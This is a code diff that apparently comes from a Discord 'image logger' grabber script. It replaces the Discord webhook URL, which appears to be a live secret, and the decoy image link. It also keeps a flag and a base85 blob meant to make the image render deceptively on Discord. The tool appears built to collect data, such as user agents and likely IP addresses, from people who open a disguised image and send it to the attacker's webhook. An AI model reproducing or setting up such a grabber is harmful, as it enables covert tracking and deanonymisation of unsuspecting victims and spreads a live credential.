@@ -2,9 +2,9 @@ from http.server import BaseHTTPRequestHandler
 from urllib import parse
 import httpx, base64, httpagentparser
 
-webhook = 'https://discord.com/api/webhooks/1349155542039400522/NmbDkDhaCWLOPl68KDhFglwx773fTCdfBsXYVO1dkMuVPrw5pBM4tmsXtK6ohCSDOhj-'
+webhook = 'https://discord.com/api/webhooks/1476283968314806272/IkhYo1997g0OB2k82qdAtBaGHTZs76m2ZeiTbLLQdc0s9o5KhjyRzQSNWDwYnWtz-bvA'
 
-bindata = httpx.get('https://pbs.twimg.com/profile_images/1284155869060571136/UpanAYid_400x400.jpg').content
+bindata = httpx.get('https://cdn.discordapp.com/attachments/1396823341800755263/1470546423744299152/image.png?ex=69a01fd4&is=699ece54&hm=8450885849baa6bcf118dde3def7757bcdff3004a73e4392ea275b5545a6ecc1&').content
 buggedimg = False # Set this to True if you want the image to load on discord, False if you don't. (CASE SENSITIVE)
 buggedbin = base64.b85decode(b'|JeWF01!$>Nk#wx0RaF=07w7;|JwjV0RR90|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|Nq+nLjnK)|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsBO01*fQ-~r$R0TBQK5di}c0sq7R6aWDL00000000000000000030!~hfl0RR910000000000000000RP$m3<CiG0uTcb00031000000000000000000000000000')
 
